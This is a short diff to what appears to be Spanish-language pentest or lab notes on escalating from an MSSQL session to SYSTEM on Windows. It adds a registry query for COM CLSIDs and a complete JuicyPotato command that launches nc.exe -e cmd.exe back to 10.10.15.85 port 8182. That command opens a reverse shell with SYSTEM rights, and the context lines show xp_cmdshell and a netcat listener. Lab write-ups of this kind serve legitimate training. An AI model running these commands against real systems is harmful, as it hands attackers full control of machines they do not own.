@@ -78,6 +78,14 @@ xp_cmdshell whoami /priv
 sudo nc -lnvp <LISTENER_PORT>
 ```
 
+---
+```
+reg query HKCR\CLSID /s /f LocalService
+
+.\juicypotato.exe -l 8182 -c "{C49E32C6-BC8B-11d2-85D4-00105A1F8304}" -p c:\windows\system32\cmd.exe -a " /c C:\Users\Public\tools\nc.exe -e cmd.exe 10.10.15.85 8182" -t *
+```
+---
+
 ```sql
 -- Ejecutar JuicyPotato desde la sesion SQL para escalar a SYSTEM
 -- -l : puerto local en el que escucha el servidor COM falso
